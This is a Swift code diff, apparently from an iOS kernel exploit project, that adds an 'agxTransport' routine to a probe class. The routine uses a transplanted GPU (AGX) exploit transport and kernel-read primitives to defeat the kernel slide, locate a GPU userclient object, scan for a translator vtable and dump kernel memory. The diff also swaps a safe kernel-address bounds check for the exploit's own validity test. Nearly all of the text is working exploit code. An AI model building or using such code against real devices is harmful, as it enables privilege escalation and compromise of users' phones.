@@ -156,7 +156,7 @@ final class AGXUATProbe {
 
         if diagnosticsOnly {
             dumpTaskFields()
-            diagnosticTargeted()
+            agxTransport()
             emit("DIAG: done")
             return
         }
@@ -272,6 +272,56 @@ final class AGXUATProbe {
 
     /// Targeted read: only task+0x318 (ipc_space), its +0x48 is_table, and the
     /// entry for this service name. No task-offset scan, no arbitrary pointers.
+    /// Uses the F1OOB-transplanted AGX transport and Lara's own IPC helper.
+    private func agxTransport() {
+        let slide = laramgr.shared.kernslide != 0 ? laramgr.shared.kernslide : ds_get_kernel_slide()
+        let expected = (K.translatorVTable &+ slide) & K.ptrMask
+        var gpuVA: UInt64 = 0
+        var span: UInt64 = 0
+        var objVA: UInt64 = 0
+        var ac: UInt32 = 0
+        guard agx_open_map(&gpuVA, &span, &objVA, &ac) != 0 else {
+            emit("AGX: open/map failed")
+            return
+        }
+        emit(String(format: "AGX: gpuVA=0x%llx span=0x%llx objVA=0x%llx ac=0x%x",
+                    gpuVA, span, objVA, ac))
+        let task = ds_get_our_task()
+        let uc = task_get_ipc_port_kobject(task, ac)
+        emit(String(format: "AGX: userclient kobject=0x%llx", uc))
+        if isKernelPtr(uc) {
+            dumpObject(uc, label: "userclient")
+            let subs: [(String, UInt64)] = [
+                ("uc", uc),
+                ("uc+0x10", ds_kreadptr(uc &+ 0x10)),
+                ("uc+0x18", ds_kreadptr(uc &+ 0x18)),
+                ("uc+0x20", ds_kreadptr(uc &+ 0x20)),
+                ("uc+0x28", ds_kreadptr(uc &+ 0x28)),
+                ("uc+0x30", ds_kreadptr(uc &+ 0x30)),
+            ]
+            for (label, sub) in subs {
+                if let t = scanTranslator(sub, expected: expected, label: label) {
+                    emit(String(format: "AGX: TRANSLATOR=0x%llx", t))
+                    break
+                }
+            }
+        }
+        if objVA != 0 {
+            var buf = [UInt8](repeating: 0, count: 0x200)
+            if agx_read_obj(objVA, &buf, buf.count) {
+                var d = ""
+                for k in 0..<0x40 {
+                    let q = buf.withUnsafeBytes { $0.load(fromByteOffset: k * 8, as: UInt64.self) }
+                    d += String(format: " %llx", q)
+                }
+                emit("AGX: resource[0..0x200]:\(d)")
+            } else {
+                emit("AGX: resource read failed")
+            }
+        }
+        agx_close(ac)
+    }
+
     private func diagnosticTargeted() {
         let slide = laramgr.shared.kernslide != 0 ? laramgr.shared.kernslide : ds_get_kernel_slide()
         let expected = (K.translatorVTable &+ slide) & K.ptrMask
@@ -578,13 +628,8 @@ final class AGXUATProbe {
     }
 
     private func isKernelPtr(_ value: UInt64) -> Bool {
-        guard value != 0 else { return false }
-        // Real kernel VA bounds; the old "top 16 bits == 0xffff" check let
-        // PAC'd garbage such as 0xffffa519ed0a920e through and panicked in
-        // copy_validate_kernel_addr.
-        let lo = VM_MIN_KERNEL_ADDRESS != 0 ? VM_MIN_KERNEL_ADDRESS : 0xffffffdc00000000
-        let hi = VM_MAX_KERNEL_ADDRESS != 0 ? VM_MAX_KERNEL_ADDRESS : 0xfffffffbffffffff
-        return value >= lo && value <= hi
+        // Transplant: the exploit's own validity predicate.
+        return ds_isvalid(value)
     }
 
     private func hex(_ value: UInt64) -> String {
